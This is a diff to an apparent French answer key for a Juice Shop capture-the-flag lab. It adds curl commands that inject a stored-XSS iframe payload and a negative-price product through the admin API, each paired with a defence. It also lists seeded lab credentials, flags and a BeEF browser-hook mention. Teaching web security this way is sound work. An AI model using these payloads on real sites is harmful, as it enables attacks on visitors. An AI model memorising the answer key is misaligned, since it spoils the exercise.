@@ -38,6 +38,8 @@ Deux drapeaux et deux renseignements. Rien n'est donne en clair.
 
 - Connexion sur la boutique avec `paul.michel@juice-sh.op` / `Caramel1998`
   (compte seede, voir README). Preuve : session ouverte au nom de Paul Michel.
+- Adresse enregistree sur son compte (page `/#/address` ou `GET /api/Addresss` avec son
+  jeton) : **Rue Paradis 42, 4000 Liege, Belgique**. C'est l'impact de la prise de compte.
 
 ## Niveau 3 - Elevation (acces admin)
 
@@ -86,6 +88,31 @@ Deux chemins acceptes (flag code "Login Admin") :
   Defense : encodage en sortie selon le contexte + CSP + cookies `HttpOnly`.
 - BeEF : la meme XSS charge un hook => l'attaquant pilote le navigateur de la victime.
 
+## Niveau 7 - Abus des droits admin (produits)
+
+Prerequis : jeton administrateur (Niveau 3). Recuperer le jeton admin dans la requete de
+login (Burp), puis l'utiliser dans l'en-tete `Authorization: Bearer <jeton>`.
+
+- **Produit piege (API-only XSS).** En admin, creer un produit via l'API avec une charge
+  dans le nom, sans passer par le formulaire (qui filtrerait) :
+  ```bash
+  curl -X POST http://127.0.0.1:3001/api/Products \
+    -H 'Content-Type: application/json' -H 'Authorization: Bearer <JETON_ADMIN>' \
+    --data-binary '{"name":"<iframe src=\"javascript:alert(`xss`)\">","price":1,"description":"promo"}'
+  ```
+  La fiche du produit execute alors le code chez tout visiteur. Defi "API-only XSS".
+  Defense : encodage en sortie + validation/sanitisation cote serveur (ne pas se fier au
+  filtrage du frontend, contournable via l'API).
+
+- **Produit au prix negatif.** Meme endpoint, avec un prix negatif :
+  ```bash
+  curl -X POST http://127.0.0.1:3001/api/Products \
+    -H 'Content-Type: application/json' -H 'Authorization: Bearer <JETON_ADMIN>' \
+    --data-binary '{"name":"Lot defectueux","price":-50,"description":"erreur de saisie"}'
+  ```
+  L'API accepte un prix < 0 faute de validation metier. Preuve : produit cree avec un prix
+  negatif. Defense : contrainte cote serveur (price >= 0), regle metier validee a l'ecriture.
+
 ---
 
 ### Drapeaux SocialBox (reference)
@@ -94,6 +121,5 @@ base64 -> `FLAG{S0C1ALB0X_V13W_S0URC3}` (commentaire) et `FLAG{BR0U1LL0N_PR1V3}`
 mode `ctf`.
 
 ### Identifiants reconstitues (reference)
-`paul.michel@juice-sh.op` / `Caramel1998` (compte seede via setup-paul-seed.sh).
-Reponse a la question de securite "favorite pet" = `Caramel` (ouvre aussi la voie
-OSINT -> Forgot password si vous l'ajoutez a l'examen).
+`paul.michel@juice-sh.op` / `Caramel1998`. Le compte est cree automatiquement au
+demarrage par le service `seed-paul` (inscription via l'API de Juice Shop, voir README).
